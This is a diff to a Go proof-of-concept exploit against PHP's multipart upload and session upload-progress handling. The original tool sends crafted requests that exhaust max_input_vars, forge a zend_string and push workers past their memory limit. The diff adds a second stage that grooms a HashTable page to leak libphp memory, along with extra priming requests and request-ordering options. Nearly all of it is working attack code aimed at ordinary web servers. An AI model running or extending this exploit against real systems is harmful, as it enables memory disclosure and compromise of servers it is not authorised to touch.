@@ -45,15 +45,24 @@ type config struct {
 	hex      bool
 	bcount   int
 	flen     int
-	afields  int
-	aval     int
-	afile    int
+	afields      int
+	aval         int
+	afile        int
+	asid         string
+	baFirst      bool
+	acount   int
 	forgepos int
 	ncookies int
 	cookielen int
 	gCount   int
 	gLen     int
 	query    string
+	stage    int
+	s2n      int
+	s2t      int
+	s2v      int
+	s2fields int
+	s2aval   int
 }
 
 func buildMultipart(parts []part, boundary string) string {
@@ -77,12 +86,28 @@ func buildMultipart(parts []part, boundary string) string {
 // fields to exhaust max_input_vars, the session fields, a file part and one
 // oversized field that pushes the worker over memory_limit.
 func buildA(c config) string {
+	if c.stage == 2 {
+		// The PoC's stage-2 priming request: 1001 five-character names with
+		// 39-byte values, which lays out the HashTable page it later leaks.
+		parts := make([]part, 0, c.s2fields+4)
+		v := strings.Repeat("x", c.s2aval)
+		for i := 0; i < c.s2fields; i++ {
+			parts = append(parts, part{name: fmt.Sprintf("f%04d", i)[:5], data: []byte(v)})
+		}
+		parts = append(parts,
+			part{name: "PHPSESSID", data: []byte(c.asid)},
+			part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
+			part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
+			part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
+		)
+		return buildMultipart(parts, strings.Repeat("S", 17))
+	}
 	parts := make([]part, 0, c.afields+4)
 	for i := 0; i < c.afields; i++ {
 		parts = append(parts, part{name: fmt.Sprintf("p%04d", i), data: []byte(strings.Repeat("x", c.aval))})
 	}
 	parts = append(parts,
-		part{name: "PHPSESSID", data: []byte("\x00")},
+		part{name: "PHPSESSID", data: []byte(c.asid)},
 		part{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
 		part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
 		part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
@@ -94,6 +119,25 @@ func buildA(c config) string {
 // PHPSESSID value is the string whose header gets forged), stage1N filler
 // fields with numeric names, then the forged zend_string.
 func buildB(c config) string {
+	if c.stage == 2 {
+		// The PoC's stage-2 leaking request: 983 array-group fields, the
+		// stage2T group repeated stage2V times, and no forged part at all.
+		parts := []part{
+			{name: "PHPSESSID", data: []byte(c.sid)},
+			{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
+		}
+		v := strings.Repeat("x", c.s2v)
+		for i := 0; i < c.s2n; i++ {
+			cnt := 1
+			if i == c.s2t {
+				cnt = c.s2v
+			}
+			for j := 0; j < cnt; j++ {
+				parts = append(parts, part{name: fmt.Sprintf("a%04d[%d]", i, j), data: []byte(v)})
+			}
+		}
+		return buildMultipart(parts, strings.Repeat("B", 10))
+	}
 	parts := []part{
 		{name: "PHPSESSID", data: []byte(c.sid)},
 		{name: "PHP_SESSION_UPLOAD_PROGRESS", data: []byte("pwn")},
@@ -134,9 +178,24 @@ func kaPair(c config) (string, string, int, error) {
 	}
 	defer conn.Close()
 	rw := bufio.NewReadWriter(bufio.NewReader(conn), bufio.NewWriter(conn))
+	if c.baFirst {
+		bc := c
+		bc.query = makeQuery(c)
+		if _, err := sendReq(bc, conn, rw, buildB(bc), strings.Repeat("B", 10), extraCookies(bc), true); err != nil {
+			return "", "", 0, fmt.Errorf("B-pre: %w", err)
+		}
+		time.Sleep(150 * time.Millisecond)
+	}
 	aResp, err := sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), "", true)
 	if err != nil {
 		return "", "", 0, fmt.Errorf("A: %w", err)
+	}
+	for i := 1; i < c.acount; i++ {
+		time.Sleep(200 * time.Millisecond)
+		aResp, err = sendReq(c, conn, rw, buildA(c), strings.Repeat("S", 17), "", true)
+		if err != nil {
+			return aResp, "", 0, fmt.Errorf("A%d: %w", i+1, err)
+		}
 	}
 	last := ""
 	for k := 1; k <= c.bcount; k++ {
@@ -301,6 +360,15 @@ func main() {
 	flag.IntVar(&c.afields, "afields", 1001, "number of pNNNN fields in A")
 	flag.IntVar(&c.aval, "aval", 1, "A field value length")
 	flag.IntVar(&c.afile, "afile", 64, "A uploaded file part size")
+	flag.IntVar(&c.acount, "acount", 1, "A priming requests to send before B")
+	flag.StringVar(&c.asid, "asid", "\x00", "A's PHPSESSID field value (previous cookie length)")
+	flag.BoolVar(&c.baFirst, "ba", false, "send a B request before the A priming requests")
+	flag.IntVar(&c.stage, "stage", 1, "PoC stage shape to send: 1 chunk leak, 2 libphp leak")
+	flag.IntVar(&c.s2n, "s2n", 983, "stage 2 group count")
+	flag.IntVar(&c.s2t, "s2t", 406, "stage 2 group index repeated stage2V times")
+	flag.IntVar(&c.s2v, "s2v", 16, "stage 2 repeat count and value length")
+	flag.IntVar(&c.s2fields, "s2fields", 1001, "stage 2 A field count")
+	flag.IntVar(&c.s2aval, "s2aval", 39, "stage 2 A field value length")
 	flag.IntVar(&c.forgepos, "forgepos", -1, "insert the forged part before filler k instead of last")
 	emit := flag.String("emit", "", "write the A and B bodies to <prefix>.A and <prefix>.B and exit")
 	ka := flag.Bool("ka", false, "send A and B on one connection (same worker behind round-robin)")
@@ -313,6 +381,14 @@ func main() {
 	}
 
 	for attempt := 1; attempt <= c.retries; attempt++ {
+		if c.baFirst && !*ka {
+			bc := c
+			bc.query = makeQuery(c)
+			if _, err := post(bc, buildB(bc), strings.Repeat("B", 10), extraCookies(bc)); err != nil {
+				fmt.Printf("attempt %d: B-pre: %v\n", attempt, err)
+			}
+			time.Sleep(150 * time.Millisecond)
+		}
 		if *ka {
 			bc := c
 			bc.query = makeQuery(c)
@@ -340,11 +416,23 @@ func main() {
 			}
 			continue
 		}
-		aResp, err := post(c, buildA(c), strings.Repeat("S", 17), "")
-		if err != nil {
-			fmt.Printf("attempt %d: A: %v\n", attempt, err)
-		} else if c.dumpA != "" {
-			_ = os.WriteFile(c.dumpA, []byte(aResp), 0o644)
+		aResp := ""
+		if c.acount > 0 {
+			var err error
+			aResp, err = post(c, buildA(c), strings.Repeat("S", 17), "")
+			if err != nil {
+				fmt.Printf("attempt %d: A: %v\n", attempt, err)
+			} else if c.dumpA != "" {
+				_ = os.WriteFile(c.dumpA, []byte(aResp), 0o644)
+			}
+			for ai := 1; ai < c.acount; ai++ {
+				time.Sleep(200 * time.Millisecond)
+				if aResp, err = post(c, buildA(c), strings.Repeat("S", 17), ""); err != nil {
+					fmt.Printf("attempt %d: A%d: %v\n", attempt, ai+1, err)
+				} else if c.dumpA != "" {
+					_ = os.WriteFile(c.dumpA, []byte(aResp), 0o644)
+				}
+			}
 		}
 		time.Sleep(200 * time.Millisecond)
 		for k := 1; k <= c.bcount; k++ {
